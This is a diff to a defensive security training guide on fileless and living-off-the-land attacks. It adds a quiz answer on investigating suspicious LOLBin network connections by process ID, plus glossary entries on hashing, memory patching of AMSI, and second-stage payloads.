@@ -723,6 +925,10 @@ In a fileless attack, **the evidence lives in memory**. So "just reboot it" or "
     The key evidence of a fileless attack is in memory, so isolate the machine but keep it running, and capture the most volatile evidence first.
     *Why not the others:* A and B lose the memory evidence. D keeps using an infected PC.
 
+    **Q6 answer: B**
+    A LOLBin is a signed, legitimate file, so the file itself looks fine — it's **what it's doing (connecting straight out)** that's wrong. Link the command line and parent by process ID to confirm whether it loaded a remote scriptlet.
+    *Why not the others:* A misses the whole point of LotL. With C, what matters is which process connected, not the port. D can't tell you which process it was.
+
 ## Appendix A. Glossary { #glossary }
 
 | Term | Plain explanation |
@@ -734,6 +940,9 @@ In a fileless attack, **the evidence lives in memory**. So "just reboot it" or "
 | **CLM (Constrained Language Mode)** | A restricted PowerShell mode with dangerous features blocked |
 | **EDR** | A security product that records, analyses and blocks activity on PCs and servers |
 | **Entropy** | A measure of how random a string looks |
+| **Avalanche effect** | The property that a tiny change in input produces a completely different hash |
+| **Memory patching** | Overwriting code in a running process's memory (e.g. AMSI's scan function) to change how it behaves |
+| **Second-stage payload (Stage 2)** | The main malicious code that a small initial script fetches from outside |
 | **ETW** | The channel that carries Windows internal events to security tools |
 | **Fileless** | Running in memory without leaving a malicious file on disk |
 | **LOLBin / LOLBAS** | Built-in Windows programs that can be abused in attacks / the project cataloguing them |
